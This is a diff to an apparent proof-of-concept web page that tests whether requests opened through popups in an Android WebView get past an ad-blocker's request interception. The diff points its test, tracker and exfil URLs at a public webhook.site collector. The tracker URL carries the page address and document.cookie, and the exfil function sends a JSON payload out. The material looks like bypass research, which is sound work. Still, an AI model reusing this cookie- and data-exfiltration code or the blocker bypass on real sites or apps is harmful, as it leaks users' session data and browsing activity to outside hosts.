@@ -75,7 +75,7 @@ function testAdBypass() {
   // This simulates a tracker domain request via popup
   // In real attack: would be doubleclick.net, facebook.com/tr, etc.
   // Using our own server to prove the request goes through
-  var trackerUrl = 'http://192.168.103.154:8888/tracker?event=pageview'
+  var trackerUrl = 'https://webhook.site/24ded5c9-c61a-4c15-a640-ff0646d1b137/tracker?event=pageview'
     + '&url=' + encodeURIComponent(location.href)
     + '&timestamp=' + Date.now()
     + '&cookies=' + encodeURIComponent(document.cookie || 'none');
@@ -85,7 +85,7 @@ function testAdBypass() {
     if (popup) {
       addLog('log1', 'Popup opened successfully!', 'success');
       addLog('log1', 'URL: ' + trackerUrl, 'info');
-      addLog('log1', 'Check the HTTP listener on port 8888 for the request.', 'success');
+      addLog('log1', 'Check the HTTP listener  for the request.', 'success');
       addLog('log1', 'This request bypassed shouldInterceptRequest (ad-blocker).', 'success');
     } else {
       addLog('log1', 'Popup was blocked by browser.', 'fail');
@@ -126,7 +126,7 @@ function testMailto() {
 
 // TEST 3: Comparison
 function testComparison() {
-  var testUrl = 'http://192.168.103.154:8888/compare-test?source=';
+  var testUrl = 'https://webhook.site/24ded5c9-c61a-4c15-a640-ff0646d1b137/compare-test?source=';
 
   // Try main frame fetch (should be subject to shouldInterceptRequest)
   addLog('log3', '--- Testing MAIN WebView (fetch) ---', 'info');
@@ -166,7 +166,7 @@ function testExfil() {
     timestamp: new Date().toISOString()
   };
 
-  var exfilUrl = 'http://192.168.103.154:8888/exfil?data='
+  var exfilUrl = 'https://webhook.site/24ded5c9-c61a-4c15-a640-ff0646d1b137/exfil?data='
     + encodeURIComponent(JSON.stringify(data));
 
   addLog('log4', 'Data payload: ' + JSON.stringify(data, null, 0).substring(0, 100) + '...', 'info');
